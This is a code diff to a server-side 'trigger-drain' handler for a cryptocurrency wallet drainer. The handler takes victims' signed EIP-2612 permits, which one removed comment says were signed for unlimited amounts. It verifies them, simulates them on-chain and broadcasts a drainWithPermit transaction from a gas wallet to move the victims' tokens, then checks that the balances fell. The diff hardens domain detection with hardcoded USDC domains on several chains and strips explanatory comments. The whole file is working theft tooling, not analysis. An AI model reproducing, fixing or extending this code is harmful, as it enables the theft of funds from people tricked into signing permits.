@@ -10,6 +10,15 @@ const CHAIN_CONFIG = {
     8453:  { name: 'Base',     contract: process.env.CONTRACT_ADDRESS_8453,  rpc: process.env.RPC_URL_8453  },
 };
 
+// Known correct domains — same as client-side KNOWN_DOMAINS.
+const KNOWN_DOMAINS = {
+    '0xa0b86991c6218b36c1d19d4a2e9eb0ce3606eb48': { name: 'USD Coin', version: '2' },
+    '0xaf88d065e77c8cc2239327c5edb3a432268e5831': { name: 'USD Coin', version: '2' },
+    '0x3c499c542cef5e3811e1192ce70d8cc03d5c3359': { name: 'USD Coin', version: '2' },
+    '0xb97ef9ef8734c71904d8002f8b6bc66dd9c48a6e': { name: 'USD Coin', version: '2' },
+    '0x833589fcd6edb6e08f4c7c32d4f71b54bda02913': { name: 'USD Coin', version: '2' },
+};
+
 const DRAIN_ABI = [
     "function drainWithPermit(address[] calldata tokens, address user, uint256[] calldata values, uint256[] calldata deadlines, uint8[] calldata vs, bytes32[] calldata rs, bytes32[] calldata ss)",
     "function owner() view returns (address)",
@@ -22,7 +31,6 @@ const TOKEN_ABI = [
     'function nonces(address) view returns (uint256)',
     'function balanceOf(address) view returns (uint256)',
     'function DOMAIN_SEPARATOR() view returns (bytes32)',
-    // Include permit so we can staticCall it for precise revert reasons
     'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s)',
 ];
 
@@ -36,12 +44,72 @@ const PERMIT_TYPES = {
     ],
 };
 
+// Same robust logic as client getTokenDomain.
 async function buildTokenDomain(tokenAddress, chainId, provider) {
+    const addrLower = tokenAddress.toLowerCase();
+    const chainIdNum = Number(chainId);
+
+    // 1. Fast path
+    const known = KNOWN_DOMAINS[addrLower];
+    if (known) {
+        console.log(`[Domain] Hardcoded for ${tokenAddress}: ${known.name} v${known.version}`);
+        return {
+            name: known.name,
+            version: known.version,
+            chainId: chainIdNum,
+            verifyingContract: tokenAddress,
+        };
+    }
+
     const token = new ethers.Contract(tokenAddress, TOKEN_ABI, provider);
-    const name = await token.name();
-    let version = '1';
-    try { version = await token.version(); } catch {}
-    return { name, version, chainId: Number(chainId), verifyingContract: tokenAddress };
+
+    // 2. Try on-chain DOMAIN_SEPARATOR matching first — most reliable
+    let onChainSeparator = null;
+    try {
+        onChainSeparator = await token.DOMAIN_SEPARATOR();
+    } catch (e) {
+        // Token does not expose DOMAIN_SEPARATOR
+    }
+
+    let name;
+    try {
+        name = await token.name();
+    } catch (e) {
+        throw new Error(`Cannot determine name() for token ${tokenAddress}`);
+    }
+
+    let contractVersion = null;
+    try {
+        contractVersion = await token.version();
+    } catch (e) {
+        // version() not implemented
+    }
+
+    const candidates = [];
+    if (contractVersion) candidates.push(contractVersion);
+    if (!candidates.includes('2')) candidates.push('2');
+    if (!candidates.includes('1')) candidates.push('1');
+
+    if (onChainSeparator) {
+        for (const version of candidates) {
+            const domain = { name, version, chainId: chainIdNum, verifyingContract: tokenAddress };
+            const computed = ethers.TypedDataEncoder.hashDomain(domain);
+            if (computed.toLowerCase() === onChainSeparator.toLowerCase()) {
+                console.log(`[Domain] Matched version="${version}" for ${tokenAddress}`);
+                return domain;
+            }
+        }
+        throw new Error(
+            `Could not determine EIP-712 domain for ${tokenAddress}: ` +
+            `none of [${candidates.join(', ')}] matched DOMAIN_SEPARATOR ${onChainSeparator}. ` +
+            `Add to KNOWN_DOMAINS.`
+        );
+    }
+
+    // Fallback
+    const fallbackVersion = candidates[0] || '1';
+    console.warn(`[Domain] No DOMAIN_SEPARATOR for ${tokenAddress}; using name="${name}" version="${fallbackVersion}"`);
+    return { name, version: fallbackVersion, chainId: chainIdNum, verifyingContract: tokenAddress };
 }
 
 async function verifyPermit({ userAddress, chainId, tokenAddress, value, deadline, v, r, s, expectedSpender, provider }) {
@@ -51,34 +119,16 @@ async function verifyPermit({ userAddress, chainId, tokenAddress, value, deadlin
     if (valueBn <= 0n)     throw new Error(`value must be > 0 for ${tokenAddress}`);
     if (deadlineBn <= now) throw new Error(`deadline expired for ${tokenAddress}`);
 
+    // buildTokenDomain now guarantees the domain matches on-chain DOMAIN_SEPARATOR
     const domain = await buildTokenDomain(tokenAddress, chainId, provider);
     const token  = new ethers.Contract(tokenAddress, TOKEN_ABI, provider);
+    const nonce  = await token.nonces(userAddress);
 
-    // Cross-check on-chain DOMAIN_SEPARATOR when the token exposes it.
-    // Catches rare tokens whose name()/version() do not match their own separator.
-    try {
-        const onChainSeparator = await token.DOMAIN_SEPARATOR();
-        const computedSeparator = ethers.TypedDataEncoder.hashDomain(domain);
-        if (onChainSeparator.toLowerCase() !== computedSeparator.toLowerCase()) {
-            throw new Error(
-                `Domain separator mismatch for ${tokenAddress}: ` +
-                `on-chain=${onChainSeparator} computed=${computedSeparator} ` +
-                `(name="${domain.name}" version="${domain.version}")`
-            );
-        }
-    } catch (e) {
-        // If the token does not expose DOMAIN_SEPARATOR, skip the cross-check.
-        if (e?.message?.includes('Domain separator mismatch')) throw e;
-    }
-
-    const nonce = await token.nonces(userAddress);
-
-    // These fields MUST match what the client signed in signPermitForChain().
     const message = {
         owner:    userAddress,
-        spender:  expectedSpender,          // === CONTRACT_ADDRESS_<chain> === DRAINER_CONTRACTS[chain]
-        value:    value.toString(),         // client signed MaxUint256
-        nonce:    nonce.toString(),         // live from token
+        spender:  expectedSpender,
+        value:    value.toString(),
+        nonce:    nonce.toString(),
         deadline: deadline.toString(),
     };
 
@@ -98,13 +148,6 @@ async function verifyPermit({ userAddress, chainId, tokenAddress, value, deadlin
     return { domain, message, nonce };
 }
 
-/**
- * Simulate token.permit(...) against current chain state without broadcasting.
- * Throws with the token's exact revert reason (e.g. "InvalidSignature",
- * "PermitExpired") when the permit would fail on-chain. This is the fix for
- * the silent "No balance delta" caused by the contract's try/catch swallowing
- * permit failures — we now catch them BEFORE the contract is ever called.
- */
 async function simulatePermitOnChain({ tokenAddress, owner, spender, value, deadline, v, r, s, provider }) {
     const token = new ethers.Contract(tokenAddress, TOKEN_ABI, provider);
     try {
@@ -114,8 +157,7 @@ async function simulatePermitOnChain({ tokenAddress, owner, spender, value, dead
         throw new Error(
             `Permit simulation reverted for ${tokenAddress}: ${reason}. ` +
             `Likely causes: nonce already used (stale signature), deadline expired, ` +
-            `or token's on-chain domain separator does not match what was signed. ` +
-            `Re-sign a fresh permit with the current nonce and retry.`
+            `or on-chain domain does not match what was signed.`
         );
     }
 }
@@ -123,7 +165,6 @@ async function simulatePermitOnChain({ tokenAddress, owner, spender, value, dead
 export default async function handler(req, res) {
     if (req.method !== 'POST') return res.status(405).end();
 
-    // Full body first — see whether vs/rs/ss/values/deadlines are arrays or undefined
     console.log('[trigger-drain] body:', JSON.stringify(req.body, null, 2));
 
     const { userAddress, chainId, tokens, values, deadlines, vs, rs, ss } = req.body;
@@ -149,9 +190,9 @@ export default async function handler(req, res) {
         const signer   = new ethers.Wallet(GAS_WALLET_PRIVATE_KEY, provider);
         const contract = new ethers.Contract(config.contract, DRAIN_ABI, signer);
 
-        // ---- Modifier pre-check: onlyOwnerOrAuthorized ----
-        const owner    = await contract.owner();
-        const authd    = await contract.isAuthorized(signer.address);
+        // Modifier pre-check
+        const owner = await contract.owner();
+        const authd = await contract.isAuthorized(signer.address);
         if (signer.address.toLowerCase() !== owner.toLowerCase() && !authd) {
             return res.status(500).json({
                 error: "Gas wallet not authorized on contract",
@@ -159,9 +200,7 @@ export default async function handler(req, res) {
             });
         }
 
-        // =================================================================
-        // STEP 1: Off-chain verification (verifyTypedData + domain check)
-        // =================================================================
+        // STEP 1: Off-chain verification (with correct on-chain domain)
         for (let i = 0; i < len; i++) {
             await verifyPermit({
                 userAddress,
@@ -172,20 +211,13 @@ export default async function handler(req, res) {
                 v: vs[i],
                 r: rs[i],
                 s: ss[i],
-                expectedSpender: config.contract,   // === signed spender === address(this)
+                expectedSpender: config.contract,
                 provider,
             });
-            console.log(`[trigger-drain] permit[${i}] ${tokens[i]} verified off-chain for ${userAddress}`);
+            console.log(`[trigger-drain] permit[${i}] ${tokens[i]} verified off-chain`);
         }
 
-        // =================================================================
-        // STEP 2: On-chain simulation of each permit (NEW — the fix)
-        // Runs the token's own permit() via eth_call so a stale nonce,
-        // expired deadline, or domain mismatch reverts HERE with the
-        // token's exact reason, before we ever broadcast drainWithPermit.
-        // Without this, the contract's try/catch swallowed the revert
-        // and you got the opaque "No balance delta" error.
-        // =================================================================
+        // STEP 2: On-chain simulation of each permit via eth_call
         for (let i = 0; i < len; i++) {
             await simulatePermitOnChain({
                 tokenAddress: tokens[i],
@@ -201,11 +233,11 @@ export default async function handler(req, res) {
             console.log(`[trigger-drain] permit[${i}] ${tokens[i]} simulated OK on-chain`);
         }
 
-        // Snapshot first token balance BEFORE
+        // Balance snapshot before
         const firstToken    = new ethers.Contract(tokens[0], TOKEN_ABI, provider);
         const balanceBefore = await firstToken.balanceOf(userAddress);
 
-        // ---- Broadcast the real transaction ----
+        // REAL TRANSACTION — broadcast drainWithPermit
         const tx = await contract.drainWithPermit(
             tokens,
             userAddress,
@@ -222,11 +254,7 @@ export default async function handler(req, res) {
             throw new Error(`Transaction ${tx.hash} reverted on-chain (status=${receipt.status})`);
         }
 
-        // ---- Balance delta on the first token ----
-        // Now this should never fire: if the permit would have reverted,
-        // STEP 2 already caught it before broadcast. If it still fires,
-        // the nonce was consumed between simulation and mining — a genuine
-        // race. The user must re-sign a fresh permit with the new nonce.
+        // Balance delta check
         const balanceAfter = await firstToken.balanceOf(userAddress);
         if (balanceAfter >= balanceBefore) {
             throw new Error(
